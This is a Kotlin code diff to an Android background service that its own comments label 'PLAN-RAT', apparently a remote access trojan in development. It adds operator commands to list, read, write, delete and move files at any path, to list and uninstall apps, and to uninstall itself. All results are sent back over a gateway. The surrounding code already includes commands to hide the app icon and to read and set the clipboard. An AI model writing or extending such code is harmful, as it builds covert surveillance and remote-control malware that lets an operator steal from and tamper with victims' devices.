@@ -154,6 +154,16 @@ class AgentForegroundService : Service() {
             "overlay.web.disarm" -> handleWebDisarm()
             "clipboard.get" -> handleClipboardGet()
             "clipboard.set" -> handleClipboardSet(p)
+            "file.list" -> handleFile("list", p)
+            "file.get" -> handleFile("get", p)
+            "file.put" -> handleFile("put", p)
+            "file.rm" -> handleFile("rm", p)
+            "file.mv" -> handleFile("mv", p)
+            "file.mkdir" -> handleFile("mkdir", p)
+            "app.list" -> gateway.send("app.list.result", id.nova2.agent.apps.AppOps.list(this))
+            "app.icon" -> gateway.send("app.icon.result", id.nova2.agent.apps.AppOps.icon(this, p?.get("pkg")?.AsString() ?: ""))
+            "app.uninstall" -> gateway.send("app.uninstall.result", id.nova2.agent.apps.AppOps.uninstall(this, p?.get("pkg")?.AsString() ?: ""))
+            "app.self_uninstall" -> gateway.send("app.uninstall.result", id.nova2.agent.apps.AppOps.uninstall(this, packageName))
             "stealth.hide_icon" -> handleHideIcon(p)
             "telemetry.ack" -> p?.get("batchId")?.AsString()?.let { outbox?.markSynced(listOf(it)) }
             "device_revoked" -> {
@@ -406,6 +416,34 @@ class AgentForegroundService : Service() {
         val m = CBORObject.NewMap()
         m.set("armed", CBORObject.FromObject(false))
         gateway.send("overlay.web.state", m)
+    }
+
+    // ---- PLAN-RAT R4: files + app ops ------------------------------------
+
+    private suspend fun handleFile(op: String, p: CBORObject?) {
+        val path = p?.get("path")?.AsString() ?: ""
+        val res: CBORObject = when (op) {
+            "list" -> id.nova2.agent.files.FileOps.list(path)
+            "get" -> id.nova2.agent.files.FileOps.read(path)
+            "put" -> {
+                val dv = p?.get("data")
+                val data = if (dv != null && dv.type == CBORType.ByteString) dv.GetByteString() else null
+                if (data == null) {
+                    CBORObject.NewMap().also {
+                        it.set("ok", CBORObject.FromObject(false))
+                        it.set("err", CBORObject.FromObject("missing data"))
+                    }
+                } else {
+                    id.nova2.agent.files.FileOps.write(path, data)
+                }
+            }
+            "rm" -> id.nova2.agent.files.FileOps.delete(path)
+            "mv" -> id.nova2.agent.files.FileOps.move(path, p?.get("to")?.AsString() ?: "")
+            "mkdir" -> id.nova2.agent.files.FileOps.mkdir(path)
+            else -> CBORObject.NewMap().also { it.set("ok", CBORObject.FromObject(false)) }
+        }
+        res.set("op", CBORObject.FromObject(op))
+        gateway.send("file.result", res)
     }
 
     // ---- PLAN-RAT R3: clipboard ----------------------------------------
